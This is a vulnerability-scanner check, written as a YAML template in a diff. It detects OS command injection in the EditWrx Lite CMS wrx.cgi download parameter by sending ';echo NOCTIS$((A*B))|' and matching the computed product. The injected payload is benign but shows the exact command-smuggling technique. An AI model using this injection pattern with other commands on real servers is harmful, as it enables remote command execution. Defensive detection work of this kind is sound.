@@ -1,0 +1,101 @@
+# EditWrx Lite CMS — OS command injection through wrx.cgi (download parameter)
+#
+# wrx.cgi opens the value of the download parameter as a Perl pipe; a value that starts with a semicolon and
+# ends with a pipe makes the CGI run it as a shell command.
+#
+# Detection (QoD 97, intrusive: the server runs one echo command, nothing is written): under /editwrx and the
+# web root, wrx.cgi must contain "<title>.*EditWrx"; then
+# GET <dir>/wrx.cgi?download=;echo NOCTIS$((A*B))| (A, B random) must return NOCTIS<A*B>. Only a server that
+# runs the command computes the product, so a page that reflects the parameter (which holds the factors, not
+# their product) is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_editwrxlite_51995.nasl (GPL-2.0-only); same two requests.
+# Deviation (benign proof): the NASL runs id and matches its uid/gid output; this feed echoes a computed marker.
+uid: be6d08d9-dbe6-4570-9cbc-e7e5b015f068
+name: "EditWrx Lite CMS wrx.cgi download parameter command injection"
+description: |
+  The wrx.cgi script of EditWrx Lite CMS opens the value of its download parameter as a Perl pipe, so a value
+  that starts with a semicolon and ends with a pipe makes the CGI run an operating system command.
+
+  This check recognises EditWrx from the wrx.cgi page, then sends a download value that echoes the product of
+  two random numbers computed by the shell. The issue is reported when the reply holds the product, which only
+  a server running the command can produce. Nothing is written to the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [editwrx, command-injection, rce, cgi, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2012/gb_editwrxlite_51995.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/51995"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, want: "NOCTIS" + (a * b) }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/editwrx", ""]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: cgi-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/wrx.cgi"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: page
+
+  - id: gate
+    action: script
+    store_as: g
+    code: |
+      #{ ok: page.status > 0 && type_of(page.body) == "string" && ereg("<title>.*EditWrx", page.body) }
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{dir}}/wrx.cgi?download=%3Becho%20NOCTIS%24%28%28{{sc.a}}%2A{{sc.b}}%29%29%7C"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "g.ok"
+    store_as: run
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: g.ok && run.status > 0 && type_of(run.body) == "string" && stridx(run.body, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "EditWrx Lite CMS wrx.cgi download parameter command injection"
+        description: "A request to wrx.cgi with a shell command in the download parameter returned the product of two random numbers that only a shell running on the server can compute: the CGI lets a client run commands on the server."
+        remediation: "Remove EditWrx Lite CMS or upgrade to a release that validates the download parameter, and do not expose it to untrusted users."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/wrx.cgi?download=;echo ...| returned the computed marker {{sc.want}}"
+      stop: true
